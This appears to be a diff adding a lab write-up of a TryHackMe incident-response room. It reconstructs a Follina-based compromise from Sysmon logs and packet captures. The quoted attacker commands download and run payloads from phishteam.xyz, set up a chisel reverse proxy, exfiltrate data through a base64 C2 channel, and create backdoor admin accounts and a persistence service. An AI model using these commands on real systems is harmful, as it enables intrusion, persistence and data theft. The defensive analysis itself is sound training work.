@@ -1,0 +1,323 @@
+Tempest
+
+A room on Incident Response investigation
+
+https://tryhackme.com/room/tempestincident
+
+----------------------------
+
+** Initial Access - Malicious Document
+
+Malicous .doc file downloaded via chrome
+
+From sysmon logs:
+
+File downloaded at 6/20/2022 5:12:59 PM, 
+filename: `free_magicules.doc`
+C:\Users\benimaru\Downloads\free_magicules.doc:Zone.Identifier
+user: benimaru
+machine: TEMPEST
+
+--------
+
+From `capture.pcapng` file found a Frame with request for the malicious file aiming on the phishing.xyz domain, with IP 167[.]71[.]199[.]191
+
+
+The free_magicules.doc file has been open in ms word at 5:13:12PM, registry key has been set. In the sysmon logs afterwards a command invocation from C:\Users\benimaru\Downloads\:
+
+```
+C:\Windows\SysWOW64\msdt.exe ms-msdt:/id PCWDiagnostic /skip force /param "IT_RebrowseForFile=? IT_LaunchMethod=ContextMenu IT_BrowseForFile=$(Invoke-Expression($(Invoke-Expression('[System.Text.Encoding]'+[char]58+[char]58+'UTF8.GetString([System.Convert]'+[char]58+[char]58+'FromBase64String('+[char]34+'JGFwcD1bRW52aXJvbm1lbnRdOjpHZXRGb2xkZXJQYXRoKCdBcHBsaWNhdGlvbkRhdGEnKTtjZCAiJGFwcFxNaWNyb3NvZnRcV2luZG93c1xTdGFydCBNZW51XFByb2dyYW1zXFN0YXJ0dXAiOyBpd3IgaHR0cDovL3BoaXNodGVhbS54eXovMDJkY2YwNy91cGRhdGUuemlwIC1vdXRmaWxlIHVwZGF0ZS56aXA7IEV4cGFuZC1BcmNoaXZlIC5cdXBkYXRlLnppcCAtRGVzdGluYXRpb25QYXRoIC47IHJtIHVwZGF0ZS56aXA7Cg=='+[char]34+'))'))))i/../../../../../../../../../../../../../../Windows/System32/mpsigstub.exe"
+```
+
+base64 part decoded:
+```
+$app=[Environment]::GetFolderPath('ApplicationData');cd "$app\Microsoft\Windows\Start Menu\Programs\Startup"; iwr http://phishteam.xyz/02dcf07/update.zip -outfile update.zip; Expand-Archive .\update.zip -DestinationPath .; rm update.zip;
+```
+
+After investigating on Google, the critical part of the command seems to be the `C:\Windows\SysWOW64\msdt.exe ms-msdt:...` which links to the known Follina vulnerability of the SysWOW64\msdt.exe program, see the following for details:
+
+https://www.hackthebox.com/blog/cve-2022-30190-follina-explained
+
+-----
+
+** Initial Access - Stage 2 execution
+
+from the capture.pcapng extracted an `update.zip` file
+
+From logs, fullpath of the update.zip is: 
+C:\Users\benimaru\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\update.zip
+
+The archive includes `update.lnk` file targetting the following, very likely acting as a malware stager with the `first.exe` being the second stage payload.
+
+```
+C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certutil -urlcache -split -f 'http://phishteam.xyz/02dcf07/first.exe' C:\Users\Public\Downloads\first.exe; C:\Users\Public\Downloads\first.exe
+```
+
+`first.exe` SHA256 CE278CA242AA2023A4FE04067B0A32FBD3CA1599746C160949868FFC7FC3D7D8
+
+upon execution it tries to connect to the `resolvecyber.xyz:80`
+
+At 5:17:36PM:
+"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" iwr http://phishteam.xyz/02dcf07/ch.exe -outfile C:\Users\benimaru\Downloads\ch.exe"
+
+---------
+
+** Initial Access - Malicious Document Traffic
+
+The URL of the malicious payload embedded in the document:
+http://phishteam.xyz/02dcf07/index.html
+
+The communication with the C2/Exfil domains uses base64 encoding. The data exfiltration is being sent in the `?q=` query parameter. The communication from the `first.exe` malicious binary happens with the `resolvecyber.xyz` domain, on the `/9ab62b5` URI path by the use of GET HTTP method requests.
+
+Plain requests without `?q=` parameter check for commands to execute, whereas with the query param exfil the output.
+
+e.g. GET http://resolvecyber.xyz/9ab62b5
+Plain-text response: `d2hvYW1p`, base64 decoded: `whoami`
+
+Corresponding response to the C2:
+GET http://resolvecyber.xyz/9ab62b5?q=d2hvYW1pIC0gdGVtcGVzdFxiZW5pbWFydQ0K
+base64 decoded: `whoami - tempest\benimaru`
+
+
+user-agent: `nim httpclient/1.6.6` -> nim programming language was used to compile the binary
+
+-----------
+
+** Discovery - Internal Reconnaissance
+
+
+
+The C2 communication summary:
+
+```
+whoami - tempest\benimaru
+
+------------------
+MESSAGE ENTRY SEPARATOR
+------------------
+pwd -
+Path
+----
+C:\Windows\system32
+
+
+
+------------------
+MESSAGE ENTRY SEPARATOR
+------------------
+dir C:\Users -
+
+    Directory: C:\Users
+
+
+Mode                LastWriteTime         Length Name
+----                -------------         ------ ----
+d-----        6/20/2022   9:06 PM                benimaru
+d-r---        6/20/2022   4:03 PM                Public
+d-----        6/20/2022  11:52 PM                rimuru
+
+
+
+------------------
+MESSAGE ENTRY SEPARATOR
+------------------
+net users -
+User accounts for \\TEMPEST
+
+-------------------------------------------------------------------------------
+Administrator            benimaru                 DefaultAccount
+Guest                    rimuru                   WDAGUtilityAccount
+The command completed successfully.
+
+
+------------------
+MESSAGE ENTRY SEPARATOR
+------------------
+net localgroup administrators - Alias name     administrators
+Comment        Administrators have complete and unrestricted access to the computer/domain
+
+Members
+
+-------------------------------------------------------------------------------
+Administrator
+rimuru
+The command completed successfully.
+
+
+------------------
+MESSAGE ENTRY SEPARATOR
+------------------
+dir C:\Users\benimaru\documents -
+------------------
+MESSAGE ENTRY SEPARATOR
+------------------
+dir C:\users\benimaru\Desktop -
+
+    Directory: C:\users\benimaru\Desktop
+
+
+Mode                LastWriteTime         Length Name
+----                -------------         ------ ----
+-a----        6/20/2022  11:34 PM            268 automation.ps1
+-a----        6/20/2022   4:13 PM           1446 Microsoft Edge.lnk
+
+
+
+------------------
+MESSAGE ENTRY SEPARATOR
+------------------
+cat C:\Users\Benimaru\Desktop\automation.ps1 - $user = "TEMPEST\benimaru"
+$pass = "infernotempest"
+
+$securePassword = ConvertTo-SecureString $pass -AsPlainText -Force;
+$credential = New-Object System.Management.Automation.PSCredential $user, $securePassword
+
+## TODO: Automate easy tasks to hack working hours
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+net user Administrator ch4ng3dpassword! - The command completed successfully.
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+cmd.exe /c net user shion m4st3rch3f!!! - 
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+net users - 
+User accounts for \\
+
+-------------------------------------------------------------------------------
+Administrator            benimaru                 DefaultAccount           
+Guest                    rimuru                   WDAGUtilityAccount       
+The command completed with one or more errors.
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+whoami /priv - 
+...
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+sc.exe \\TEMPEST create TempestUpdate binpath= C:\ProgramData\final.exe start= auto - [SC] CreateService FAILED 1073:
+
+The specified service already exists.
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+sc.exe \\TEMPEST create TempestUpdate2 binpath= C:\ProgramData\final.exe start= auto - [SC] CreateService SUCCESS
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+sc.exe qc TempestUpdate2 - [SC] QueryServiceConfig SUCCESS
+
+SERVICE_NAME: TempestUpdate2
+        TYPE               : 10  WIN32_OWN_PROCESS 
+        START_TYPE         : 2   AUTO_START
+        ERROR_CONTROL      : 1   NORMAL
+        BINARY_PATH_NAME   : C:\ProgramData\final.exe
+        LOAD_ORDER_GROUP   : 
+        TAG                : 0
+        DISPLAY_NAME       : TempestUpdate2
+        DEPENDENCIES       : 
+        SERVICE_START_NAME : LocalSystem
+
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+net user /add shuna princess - The command completed successfully.
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+net user /add shion m4st3rch3f! - The command completed successfully.
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+net users - 
+User accounts for \\
+
+-------------------------------------------------------------------------------
+Administrator            benimaru                 DefaultAccount           
+Guest                    rimuru                   shion                    
+shuna                    WDAGUtilityAccount       
+The command completed with one or more errors.
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+net localgroup administrators /add shion - The command completed successfully.
+
+/_/_/_/_ MESSAGE SEPARATOR /_/_/_/_ 
+
+net localgroup administrators - Alias name     administrators
+Comment        Administrators have complete and unrestricted access to the computer/domain
+
+Members
+
+-------------------------------------------------------------------------------
+Administrator
+rimuru
+shion
+The command completed successfully.
+```
+
+In the communication, in a found C:\Users\Benimaru\Desktop\automation.ps there's a leaked `infernotempest` password for user TEMPEST/benimaru
+
+
+
+In the sysmon logs, at 5:18:49PM there's a `C:\Users\benimaru\Downloads\ch.exe client 167.71.199.191:8080 R:socks` command run which creates a reverse proxy sockets connecting to the port 8080 on the C2 domain. 
+ch.exe SHA256: 8A99353662CCAE117D2BB22EFD8C43D7169060450BE413AF763E8AD7522D2451
+
+As per VirusTotal based on the SHA256 the tool is a "hack tool" chisel.exe
+
+The next Process Create event log in Sysmon logs has a host process for WinRM - Windows Remote Management - Starting at 5:19:06PM
+
+---------------------
+
+** Privilege Escalation - Exploiting Privileges
+
+
+First additional binary downloaded after the connection to the Reverse Proxy is `spf.exe` in packet number 16928, the second is `final.exe` in packet number 18041
+
+SHA256 of spf.exe: 8524FBC0D73E711E69D60C64F1F1B7BEF35C986705880643DD4D5E17779E586D
+SHA256 of final.exe: 03E1840A24506AFC88AB5FF7F83D2B07B558B34FF42DD34DD93267FD2E7A74E6
+
+
+Base on the VirusTotal summary, the name of the `spf.exe` hacking tool is "PrintSpoofer" which is used to try and gain escalated privileges. The tool exploits the "Windows Print Spooler" service and the `SeImpersonatePrivilege` on the current user, see https://github.com/itm4n/PrintSpoofer.
+
+Privilege abused: SeImpersonatePrivilege
+
+Afterwards the `final.exe` is started at 5:21:34PM. From the DNS queries it's likely the C2 beacon communicating with the `resolvecyber.xyz` C2 domain. The Network Connection logs from Sysmon show it connects to `167.71.222.162:8080`.
+
+
+---------------------
+
+** Actions on Objectives - Fully-owned Machine
+
+After the attacker achieved SYSTEM level access, at 5:27:19PM and 5:27:28PM they created two users - windows event logs eventID 4720:
+
+shion:m4st3rch3f!
+shuna:princess
+
+From the previous logs it's possible to see the attacker forgot to use the `/add` option for the user creation, so the command failed:
+
+```
+C:\Windows\system32\cmd.exe" /c net user shion m4st3rch3f!!!
+```
+
+From further User management logs or from the C2 communication we can see that the attacker added the user `shion` to the local group `administrators` - windows event logs eventID 4732:
+
+```
+net localgroup administrators /add shion
+```
+
+From Process Creation Sysmon Logs - eventID 1 - there is an `sc.exe` command that creates a TempestUpdate2 service that automatically starts the `final.exe` binary.
+
+```
+C:\Windows\system32\sc.exe\" \\TEMPEST create TempestUpdate2 binpath= C:\ProgramData\final.exe start= auto
+```
+
+
+
+
+
+ 
